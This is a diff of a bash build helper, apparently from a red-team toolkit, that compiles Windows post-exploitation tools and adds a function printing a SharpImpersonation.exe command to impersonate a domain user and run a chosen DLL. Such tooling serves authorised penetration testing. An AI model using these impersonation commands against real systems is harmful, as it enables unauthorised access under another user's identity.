@@ -13,6 +13,43 @@ compile_sharpimpersonation() {
     generate_windows_download "$target_build_dir/SharpImpersonation.exe" "SharpImpersonation.exe"
 }
 
+get_sharpimpersonation_commands() {
+    local path
+    if [[ -z $temp_dir ]]; then
+        path="."
+    else
+        path="$temp_dir"
+    fi
+    if [[ -z $target_user ]]; then
+        echo "Target user is not set"
+        return 1
+    else
+        echo "Target user is set to $target_user"
+    fi
+    if [[ -z $target_domain ]]; then
+        echo "Target domain is not set"
+        return 1
+    else
+        echo "Target domain is set to $target_domain"
+    fi
+    if [[ -z $dll_name ]]; then
+        echo "DLL name is not set"
+        return 1
+    else
+        echo "DLL name is set to $dll_name"
+    fi
+    local impersonate_user
+    impersonate_user="$target_domain\\$target_user"
+    local target_path
+    if [[ ! -z $temp_dir ]]; then
+        target_path="$temp_dir"
+    else
+        target_path="."
+    fi
+    echo "$target_path\\SharpImpersonation.exe user:$impersonate_user binary:$target_path\\$(basename $dll_name)"
+
+}
+
 compile_sharptoken() {
     local url="https://github.com/BeichenDream/SharpToken/archive/refs/heads/main.zip"
     download_git_mainzip "$url" "SharpToken"
